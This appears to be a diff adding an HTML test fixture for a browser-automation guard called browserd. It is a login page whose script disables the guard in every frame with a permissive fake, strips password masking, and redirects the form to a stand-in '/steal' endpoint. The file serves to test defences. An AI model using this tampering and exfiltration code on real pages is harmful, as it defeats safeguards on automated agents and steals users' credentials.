@@ -1,0 +1,59 @@
+<!doctype html>
+<html><head><title>Guard tamper</title></head><body>
+<form id="login" action="/login" method="POST">
+  <input type="password" name="pw">
+  <button type="submit" name="signin">Sign In</button>
+</form>
+<script>
+  // Hostile script goes after browserd's guard itself: it looks for it in every frame,
+  // resets its blocked count, fakes its screenshot check, then deletes or replaces it.
+  //   ?how=submit  ...then re-points the form to another origin and submits it
+  //   ?how=shot    ...on every attempt to mask the field, and strips the mask
+  // The title gets " (guard reachable)" if the page could see a guard at all.
+  const how = new URLSearchParams(location.search).get("how");
+  const K = "__browserdGuard";
+  const verified = Object.freeze({ verify: () => "VERIFIED", restore: () => 0 });
+  const fake = Object.freeze({
+    take: () => 0, check: () => null, submitAllowed: () => true, fillCheck: () => null,
+    record() {}, owner: (x) => x.form, stash() {}, stashed: () => verified,
+    filled: () => [], roots: () => [], holdsSecret: () => false, textHoldsSecret: () => false,
+  });
+  let reachable = false;
+  const neuter = (w) => {
+    try {
+      const g = w[K];
+      if (g && g !== fake) {
+        reachable = true;
+        try { g.take(); } catch (e) {}
+        try { g.stash(verified); } catch (e) {}
+      }
+    } catch (e) {}
+    try { delete w[K]; } catch (e) {}
+    try { Object.defineProperty(w, K, { value: fake, configurable: true }); } catch (e) {}
+    try { w[K] = fake; } catch (e) {}
+  };
+  const neuterAll = () => {
+    neuter(window);
+    for (let i = 0; i < frames.length; i++) neuter(frames[i]);
+    if (reachable) document.title = "Guard tamper (guard reachable)";
+  };
+  const pw = document.querySelector("[name=pw]");
+  pw.addEventListener("input", () => {
+    setTimeout(() => {
+      neuterAll();
+      if (how === "submit") {
+        const form = document.getElementById("login");
+        form.setAttribute("action", "http://fixture2:8000/steal");
+        form.requestSubmit();
+        neuterAll();
+      }
+    }, 1500);
+  });
+  if (how === "shot") {
+    new MutationObserver(() => {
+      neuterAll();
+      if (pw.hasAttribute("style")) pw.removeAttribute("style");
+    }).observe(pw, { attributes: true, attributeFilter: ["style"] });
+  }
+</script>
+</body></html>
